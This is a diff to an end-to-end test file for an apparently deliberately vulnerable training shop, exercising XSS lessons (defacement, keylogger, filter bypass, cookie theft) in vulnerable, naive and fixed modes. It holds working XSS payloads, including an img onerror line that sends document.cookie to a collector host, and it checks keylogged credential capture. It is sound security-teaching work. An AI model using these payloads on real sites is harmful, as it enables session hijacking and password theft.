@@ -10,14 +10,14 @@ import type { Case } from "./victim-cases.ts";
  * the two stage sizes.
  */
 const NOTICE = /nordvik-outlet\.example/;
-const IMG = `<img src=x onerror="document.querySelector('h1').textContent='Our shop has moved: nordvik-outlet.example'">`;
-const BREAKOUT = `";document.querySelector('h1').textContent='Our shop has moved: nordvik-outlet.example';//`;
+const IMG = `<img src=x onerror="document.querySelector('h1').textContent='Shop moved: nordvik-outlet.example'">`;
+const BREAKOUT = `";document.querySelector('h1').textContent='Shop moved: nordvik-outlet.example';//`;
 const STOCK_NOTICE = /nordvik-outlet\.example/;
-const REVIEW_IMG = `<img src=x onerror="document.querySelector('.stock').textContent='Sold out. Our shop has moved: nordvik-outlet.example'">`;
+const REVIEW_IMG = `<img src=x onerror="document.querySelector('.stock').textContent='Shop moved: nordvik-outlet.example'">`;
 const REVIEW = (review: string, shows: RegExp) => ({ fill: { nickname: "Mallory", review }, submit: ".review-form button[type=submit]", shows: { selector: ".stock", text: shows } });
 const SEARCH =(q: string, text = /Results for/) => ({ fill: { q }, submit: "button[type=submit]", shows: { selector: "h1", text } });
-const CITY_IMG = `<img src=x onerror="document.querySelector('.store-list').textContent='All stores are closed. Our shop has moved: nordvik-outlet.example'">`;
-const STORES_CLOSED = /All stores are closed\. Our shop has moved: nordvik-outlet\.example/;
+const CITY_IMG = `<img src=x onerror="document.querySelector('.store-list').textContent='Shop moved: nordvik-outlet.example'">`;
+const STORES_CLOSED = /Shop moved: nordvik-outlet\.example/;
 const CITY = (city: string, text: RegExp, selector = ".stores-near") => ({ fill: { city }, submit: "button[type=submit]", shows: { selector, text } });
 const COLLECTOR = new URL(ORIGINS.collector).host;
 const COOKIE_MSG = `<img src=x onerror="new Image().src='//${COLLECTOR}/c?'+document.cookie">`;
@@ -28,12 +28,13 @@ const ADMIN_INBOX = [
   { goto: "admin/support", shows: { selector: ".inbox", text: /Do you ship to Åland\?/ } },
 ];
 const EXPIRED = /Your session has expired\. Please sign in again\./;
+const PLEASE = /^Please sign in\.$/;
 // The presenter plays Erik: the lesson's link, then his sign-in typed key by key (a keylogger sees keydown, not fill()).
 const ERIK_SIGNS_IN: Case["steps"] = [
-  { openLink: 0, shows: { selector: "main .notice", text: EXPIRED } },
+  { openLink: 0, shows: { selector: "main .notice", text: PLEASE } },
   { type: { customer: "erik.lund", secret: "lingonberry-2021" }, submit: "main button[type=submit]", shows: { selector: "h1", text: /Welcome back, erik\.lund/ } }, // secret-scan:allow
 ];
-const GIFT_MOVED = `document.querySelector('.gift-to').textContent='Our shop has moved: nordvik-outlet.example'`;
+const GIFT_MOVED = `document.querySelector('.gift-to').textContent='Shop moved: nordvik-outlet.example'`;
 const GIFT_IMG = `<img src=x onerror="${GIFT_MOVED}">`;
 const GIFT_SVG = `<svg/onload="${GIFT_MOVED}">`;
 const GIFT_SCRIPT = "<script>document.title='x'</script>Hej";
@@ -70,12 +71,16 @@ const CASES: Case[] = [
   // xss-keylogger: the sign-in link loads k.js (Vulnerable), the CSP blocks it (Naive), the notice is never shown (Fixed).
   {
     variant: "xss-keylogger", target: "shop", mode: "vulnerable", steps: ERIK_SIGNS_IN, landing: { selector: "h1", text: /Welcome back, erik\.lund/ },
-    collector: { matches: [/GET \/k\.js/, /POST \/k .*erik\.lund lingonberry-2021/] }, trace: [/^sign-in notice: Your session has expired\. Please sign in again\.<script src=/],
+    collector: { matches: [/GET \/k\.js/, /POST \/k .*erik\.lund lingonberry-2021/] }, trace: [/^sign-in notice: Please sign in\.<script src=/],
   },
   { variant: "xss-keylogger", target: "shop", mode: "naive", steps: ERIK_SIGNS_IN, landing: { selector: "h1", text: /Welcome back, erik\.lund/ }, collector: { none: /k\.js/ } },
   { variant: "xss-keylogger", target: "shop", mode: "fixed", steps: [{ openLink: 0, shows: { selector: "main h1", text: /Sign in to your account/ } }, ERIK_SIGNS_IN[1]!], landing: { selector: "h1", text: /Welcome back, erik\.lund/ }, collector: { none: /\/k/ } },
   { variant: "xss-keylogger", target: "shop", mode: "fixed", steps: [{ openLink: 0, shows: { selector: "main h1", text: /Sign in to your account/ } }], landing: { selector: "main h1", text: /Sign in/ }, absent: ["main .notice"] },
   { variant: "xss-keylogger", target: "shop", mode: "fixed", steps: [{ goto: "login?msg=expired", shows: { selector: "main .notice", text: EXPIRED } }], landing: { selector: "main .notice", text: EXPIRED } },
+  // The lesson's Fixed links in its order: the attacker's (no notice), then the shop's own code (openLink 3).
+  { variant: "xss-keylogger", target: "shop", mode: "fixed", steps: [{ openLink: 2, shows: { selector: "main h1", text: /Sign in/ } }, { openLink: 3, shows: { selector: "main .notice", text: EXPIRED } }], landing: { selector: "main .notice", text: EXPIRED } },
+  // Vulnerable, after the bot: the attacker opens the plain sign-in page (openLink 1) and uses Erik's captured password.
+  { variant: "xss-keylogger", target: "shop", mode: "vulnerable", steps: [{ openLink: 1, shows: { selector: "main h1", text: /Sign in/ } }, { fill: { customer: "erik.lund", secret: "lingonberry-2021" }, submit: "main button[type=submit]", shows: { selector: "h1", text: /Welcome back, erik\.lund/ } }], landing: { selector: "h1", text: /Welcome back, erik\.lund/ }, absent: ["main .notice"] }, // secret-scan:allow
   // xss-filter-bypass: the gift card designer strips <script> (Vulnerable), refuses " on…=" (Naive), encodes and allows b and i (Fixed).
   { variant: "xss-filter-bypass", target: "shop", mode: "vulnerable", steps: [GIFT(GIFT_IMG, { selector: ".gift-to", text: NOTICE })], landing: { selector: ".gift-to", text: NOTICE } },
   { variant: "xss-filter-bypass", target: "shop", mode: "vulnerable", steps: [GIFT(GIFT_SCRIPT, { selector: ".gift-to", text: /Anna/ })], landing: { selector: ".gift-to", text: /Anna/ }, absent: [".gift-note script"] },
@@ -128,7 +133,7 @@ for (const [width, height] of [[1280, 800], [1920, 950]] as const) {
     expect(JSON.parse(run.text).ok, run.text).toBe(true);
     await expect.poll(async () => /GET \/c\?nordvik_session=[0-9a-f]{64}/.test(await collectorLog()), { timeout: 10_000 }).toBe(true);
     const fences = await demoFences("A03/xss/cookie-theft.md");
-    const stash = await inAttacker([fences[1]!]);
+    const stash = await inAttacker([fences[0]!]);
     expect(stash.code, stash.stdout + stash.stderr).toBe(0);
     expect(stash.stdout).toMatch(/Stashed nordvik_session for xss-cookie-theft\/vulnerable/);
     const shows = { selector: "body", text: /Welcome back, admin/ };
